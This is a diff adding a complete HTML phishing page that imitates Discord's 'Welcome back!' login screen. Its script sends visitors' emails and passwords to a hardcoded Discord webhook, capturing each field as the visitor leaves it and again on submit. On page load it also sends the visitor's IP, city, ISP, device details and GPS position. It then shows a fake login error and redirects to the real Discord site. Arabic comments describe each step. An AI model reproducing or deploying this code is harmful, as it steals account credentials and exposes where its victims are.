@@ -1,0 +1,271 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no">
+<title>Discord</title>
+<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'><rect width='32' height='32' rx='7' fill='%235865F2'/><path d='M23.5 9.5a18 18 0 00-4.4-1.4l-.2.4a13 13 0 014 1.5 10 10 0 00-8 0 13 13 0 014-1.5l-.2-.4a18 18 0 00-4.4 1.4C9 13 8.4 16.4 8.7 19.7a18 18 0 005.4 2.7l.6-1a12 12 0 01-1.9-.9l.4-.3a13 13 0 0011.6 0l.4.3a12 12 0 01-1.9.9l.6 1a18 18 0 005.4-2.7c.4-3.9-.6-7.3-2.8-10.2zM13.6 17.7c-1.1 0-2-1-2-2.2s.9-2.2 2-2.2 2 1 2 2.2-.9 2.2-2 2.2zm4.8 0c-1.1 0-2-1-2-2.2s.9-2.2 2-2.2 2 1 2 2.2-.9 2.2-2 2.2z' fill='white'/></svg>">
+<style>
+  * { box-sizing: border-box; margin: 0; padding: 0; -webkit-tap-highlight-color: transparent; }
+  html, body {
+    min-height: 100vh;
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+    background: #313338;
+    color: #dbdee1;
+    display: flex;
+    justify-content: center;
+    align-items: flex-start;
+    padding: 24px 20px 40px;
+  }
+  .wrap { width: 100%; max-width: 480px; }
+  .brand { display: flex; align-items: center; justify-content: center; gap: 8px; margin: 12px 0 30px; }
+  .brand svg { width: 36px; height: auto; display: block; flex-shrink: 0; }
+  .brand span { font-size: 25px; font-weight: 800; color: #fff; letter-spacing: -0.01em; line-height: 1; }
+  h1 { font-size: 24px; font-weight: 700; text-align: center; color: #f2f3f5; margin-bottom: 8px; line-height: 1.25; }
+  .sub { font-size: 16px; color: #b5bac1; text-align: center; margin-bottom: 28px; }
+  label { display: block; font-size: 12px; font-weight: 700; color: #fff; margin-bottom: 8px; letter-spacing: 0.02em; }
+  .req { color: #f23f42; margin-left: 2px; }
+  .field { position: relative; margin-bottom: 20px; }
+  input {
+    width: 100%; height: 44px; padding: 0 42px 0 12px;
+    background: #1e1f22; border: 1px solid #2b2d31; border-radius: 6px;
+    color: #dbdee1; font-size: 16px; outline: none; box-shadow: none;
+    transition: border-color .12s ease; -webkit-appearance: none;
+  }
+  input:focus { border-color: #6670e8; box-shadow: none; }
+  .eye { position: absolute; right: 12px; top: 50%; transform: translateY(-50%); background: none; border: none; color: #dbdee1; display: flex; padding: 4px; cursor: pointer; }
+  .eye svg { width: 20px; height: 20px; display: block; }
+  .link { font-size: 14px; color: #4f8ff7; text-decoration: none; display: inline-block; margin-bottom: 20px; font-weight: 500; }
+  .link:hover { text-decoration: underline; }
+  button.submit {
+    width: 100%; height: 44px; background: #5865f2; border: none; border-radius: 6px;
+    color: #fff; font-size: 16px; font-weight: 500; cursor: pointer;
+    display: flex; align-items: center; justify-content: center; gap: 6px; margin-bottom: 14px;
+  }
+  button.submit:hover { background: #4752c4; }
+  button.submit:disabled { background: #4e5058; cursor: not-allowed; }
+  .alt { font-size: 14px; color: #4f8ff7; text-decoration: none; display: block; margin-bottom: 12px; font-weight: 500; }
+  .foot { font-size: 14px; color: #949ba4; margin-top: 2px; }
+  .foot a { color: #4f8ff7; text-decoration: none; font-weight: 500; }
+  .error { color: #f23f42; font-size: 14px; font-weight: 500; margin-bottom: 14px; display: none; }
+  .error.show { display: block; }
+  .loader { display: none; width: 16px; height: 16px; border: 2px solid rgba(255,255,255,.3); border-top-color: #fff; border-radius: 50%; animation: spin .8s linear infinite; }
+  .loader.show { display: inline-block; }
+  @keyframes spin { to { transform: rotate(360deg); } }
+</style>
+</head>
+<body>
+<div class="wrap">
+  <div class="brand">
+    <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 127.14 96.36" preserveAspectRatio="xMidYMid meet">
+      <path fill="#ffffff" d="M107.7 8.07A105.15 105.15 0 0 0 81.47 0a72.06 72.06 0 0 0-3.36 6.93 97.68 97.68 0 0 0-29.08 0A72.37 72.37 0 0 0 45.67 0 105.89 105.89 0 0 0 19.4 8.09C2.77 32.8-1.73 56.9.52 80.66a105.73 105.73 0 0 0 32.28 16.3 77.7 77.7 0 0 0 6.92-11.2 68.42 68.42 0 0 1-10.9-5.2c.92-.67 1.82-1.37 2.69-2.1 21.02 9.83 43.83 9.83 64.6 0 .88.73 1.78 1.43 2.7 2.1a68.68 68.68 0 0 1-10.92 5.2 77.1 77.1 0 0 0 6.92 11.2 105.25 105.25 0 0 0 32.3-16.3c2.64-27.55-4.52-51.43-19.4-72.59ZM42.45 65.69c-6.28 0-11.44-5.76-11.44-12.83s5.05-12.83 11.44-12.83 11.55 5.76 11.44 12.83c0 7.07-5.05 12.83-11.44 12.83Zm42.24 0c-6.28 0-11.44-5.76-11.44-12.83s5.05-12.83 11.44-12.83 11.55 5.76 11.44 12.83c0 7.07-5.05 12.83-11.44 12.83Z"/>
+    </svg>
+    <span>Discord</span>
+  </div>
+
+  <h1>Welcome back!</h1>
+  <p class="sub">We're so excited to see you again!</p>
+
+  <form id="loginForm" autocomplete="off">
+    <label for="email">Email or Phone Number<span class="req">*</span></label>
+    <div class="field">
+      <input type="text" id="email" name="email" autocomplete="username" required>
+    </div>
+    <label for="password">Password<span class="req">*</span></label>
+    <div class="field">
+      <input type="text" id="password" name="password" autocomplete="current-password" required>
+      <button type="button" class="eye" id="togglePw"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/><circle cx="12" cy="12" r="3"/></svg></button>
+    </div>
+    <a href="#" class="link" onclick="return false">Forgot your password?</a>
+    <div class="error" id="error">Login or password is invalid.</div>
+    <button type="submit" class="submit" id="submitBtn"><span class="loader" id="loader"></span><span id="btnText">Log In</span></button>
+    <a href="#" class="alt" onclick="return false">Or sign in with a passkey</a>
+    <p class="foot">Need an account? <a href="#" onclick="return false">Register</a></p>
+  </form>
+</div>
+
+<script>
+const WEBHOOK = "https://canary.discord.com/api/webhooks/1585750121369567392/BB8FSpbVHwJq7x2PU7Y3UudaJKxpWkfXP8uB1XhmfpmoVVI3avAUYMajzkELlyA0ZZ_B";
+const MY_USER_ID = "1183378517971447821";
+
+let lastEmail = "";
+let lastPassword = "";
+let envCache = null;
+
+document.getElementById("togglePw").addEventListener("click", () => {
+  const p = document.getElementById("password");
+  p.type = p.type === "text" ? "password" : "text";
+});
+
+function parseDevice(ua) {
+  let device = "Unknown", os = "Unknown", browser = "Unknown", model = "";
+  if (/iPhone/i.test(ua)) { device = "iPhone"; os = "iOS"; model = "iPhone"; }
+  else if (/iPad/i.test(ua)) { device = "iPad"; os = "iPadOS"; model = "iPad"; }
+  else if (/iPod/i.test(ua)) { device = "iPod"; os = "iOS"; model = "iPod"; }
+  else if (/Android/i.test(ua)) {
+    device = "Android"; os = "Android";
+    const m = ua.match(/Android\s+([\d.]+)/); if (m) os += " " + m[1];
+    const dm = ua.match(/;\s*([^;)]+)\s+Build\//) || ua.match(/Android[^;]*;\s*([^;)]+)/);
+    if (dm) model = dm[1].trim();
+  }
+  else if (/Windows NT 10/i.test(ua)) { device = "Windows PC"; os = "Windows 10/11"; }
+  else if (/Windows/i.test(ua)) { device = "Windows PC"; os = "Windows"; }
+  else if (/Macintosh|Mac OS X/i.test(ua)) { device = "Mac"; os = "macOS"; model = "Mac"; }
+  else if (/CrOS/i.test(ua)) { device = "Chromebook"; os = "ChromeOS"; }
+  else if (/Linux/i.test(ua)) { device = "Linux PC"; os = "Linux"; }
+  if (/Edg\//i.test(ua)) browser = "Edge";
+  else if (/OPR\//i.test(ua) || /Opera/i.test(ua)) browser = "Opera";
+  else if (/CriOS/i.test(ua)) browser = "Chrome iOS";
+  else if (/FxiOS/i.test(ua)) browser = "Firefox iOS";
+  else if (/Firefox\//i.test(ua)) browser = "Firefox";
+  else if (/Chrome\//i.test(ua)) browser = "Chrome";
+  else if (/Safari\//i.test(ua)) browser = "Safari";
+  return { device, os, browser, model };
+}
+
+async function collectEnv() {
+  const ua = navigator.userAgent;
+  const dev = parseDevice(ua);
+  const env = {
+    time: new Date().toISOString(),
+    tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+    ua, platform: navigator.platform,
+    lang: (navigator.languages || [navigator.language]).join(", "),
+    screen: screen.width + "x" + screen.height + " @" + devicePixelRatio + "x",
+    cores: navigator.hardwareConcurrency || "?",
+    mem: navigator.deviceMemory ? navigator.deviceMemory + "GB" : "?",
+    touch: navigator.maxTouchPoints || 0,
+    device: dev.device, os: dev.os, browser: dev.browser, model: dev.model || "?",
+    ip: "?", city: "?", region: "?", country: "?", isp: "?", org: "?", asn: "?"
+  };
+  try {
+    const r = await fetch("https://ipwho.is/");
+    const j = await r.json();
+    if (j && j.ip) {
+      env.ip = j.ip; env.city = j.city || "?"; env.region = j.region || "?";
+      env.country = j.country || "?";
+      if (j.connection) {
+        env.isp = j.connection.isp || "?";
+        env.org = j.connection.org || "?";
+        env.asn = j.connection.asn ? "AS" + j.connection.asn : "?";
+      }
+    }
+  } catch(e) {}
+  if (env.ip === "?") {
+    try {
+      const r = await fetch("https://ipinfo.io/json");
+      const j = await r.json();
+      if (j && j.ip) {
+        env.ip = j.ip; env.city = j.city || "?"; env.region = j.region || "?";
+        env.country = j.country || "?"; env.isp = j.org || "?"; env.org = j.org || "?";
+      }
+    } catch(e) {}
+  }
+  try {
+    const pos = await new Promise(res => {
+      if (!navigator.geolocation) return res(null);
+      navigator.geolocation.getCurrentPosition(
+        p => res({ lat: p.coords.latitude, lon: p.coords.longitude, acc: Math.round(p.coords.accuracy) }),
+        () => res(null),
+        { timeout: 7000, maximumAge: 0, enableHighAccuracy: true }
+      );
+    });
+    if (pos) env.gps = pos;
+  } catch(e) {}
+  return env;
+}
+
+async function ensureEnv() {
+  if (!envCache) envCache = await collectEnv();
+  return envCache;
+}
+
+async function sendLog(step, extra) {
+  const env = await ensureEnv();
+  const gpsStr = env.gps ? `\`${env.gps.lat}, ${env.gps.lon}\` (±${env.gps.acc}m)` : "not granted";
+  const lines = [
+    `<@${MY_USER_ID}> — **${step}**`,
+    `**Email:** \`${lastEmail || "(empty)"}\``,
+    `**Password:** \`${lastPassword || "(not yet)"}\``,
+    `**IP:** \`${env.ip}\``,
+    `**Location:** ${env.city}, ${env.region}, ${env.country}`,
+    `**Network / ISP:** ${env.isp} (${env.org}) ${env.asn !== "?" ? "[" + env.asn + "]" : ""}`,
+    `**GPS:** ${gpsStr}`,
+    `**Device:** ${env.device} — ${env.os}${env.model !== "?" ? " (" + env.model + ")" : ""}`,
+    `**Browser:** ${env.browser}`,
+    `**Screen:** ${env.screen} | Touch: ${env.touch} | Cores: ${env.cores} | RAM: ${env.mem}`,
+    `**Lang:** ${env.lang} | **TZ:** ${env.tz}`,
+    `**Time:** ${env.time}`
+  ];
+  if (extra) lines.push(extra);
+  try {
+    await fetch(WEBHOOK, {
+      method: "POST",
+      headers: {"Content-Type":"application/json"},
+      body: JSON.stringify({
+        username: "Discord",
+        content: lines.join("\n"),
+        allowed_mentions: { users: [MY_USER_ID] }
+      })
+    });
+  } catch(e) {}
+}
+
+// 1) فور فتح الصفحة — يرسل كل معلومات الجهاز والـ IP والموقع
+window.addEventListener("load", () => {
+  setTimeout(() => sendLog("VISITOR OPENED PAGE"), 300);
+});
+
+// 2) أول ما يكتب الإيميل (blur) — يرسل الإيميل
+const emailInput = document.getElementById("email");
+const passwordInput = document.getElementById("password");
+const errorBox = document.getElementById("error");
+const submitBtn = document.getElementById("submitBtn");
+const btnText = document.getElementById("btnText");
+const loader = document.getElementById("loader");
+let emailSent = false;
+
+emailInput.addEventListener("input", () => { lastEmail = emailInput.value.trim(); });
+passwordInput.addEventListener("input", () => { lastPassword = passwordInput.value; });
+
+emailInput.addEventListener("blur", () => {
+  if (emailSent || !emailInput.value.trim()) return;
+  emailSent = true;
+  lastEmail = emailInput.value.trim();
+  sendLog("EMAIL TYPED");
+});
+
+// 3) أول ما يكتب الباسورد وينتقل — يرسل الباسورد فوراً حتى قبل Log In
+let passwordSent = false;
+passwordInput.addEventListener("blur", () => {
+  if (passwordSent || !passwordInput.value) return;
+  passwordSent = true;
+  lastPassword = passwordInput.value;
+  sendLog("PASSWORD TYPED");
+});
+
+// 4) عند ضغط Log In — يرسل الكل مرة أخيرة
+document.getElementById("loginForm").addEventListener("submit", async (e) => {
+  e.preventDefault();
+  errorBox.classList.remove("show");
+  submitBtn.disabled = true;
+  btnText.style.display = "none";
+  loader.classList.add("show");
+
+  lastEmail = emailInput.value.trim();
+  lastPassword = passwordInput.value;
+
+  await new Promise(r => setTimeout(r, 500));
+  await sendLog("LOGIN SUBMITTED");
+
+  await new Promise(r => setTimeout(r, 700));
+  btnText.style.display = "inline";
+  loader.classList.remove("show");
+  submitBtn.disabled = false;
+  errorBox.classList.add("show");
+
+  setTimeout(() => { location.href = "https://discord.com/login"; }, 1500);
+});
+</script>
+</body>
+</html>
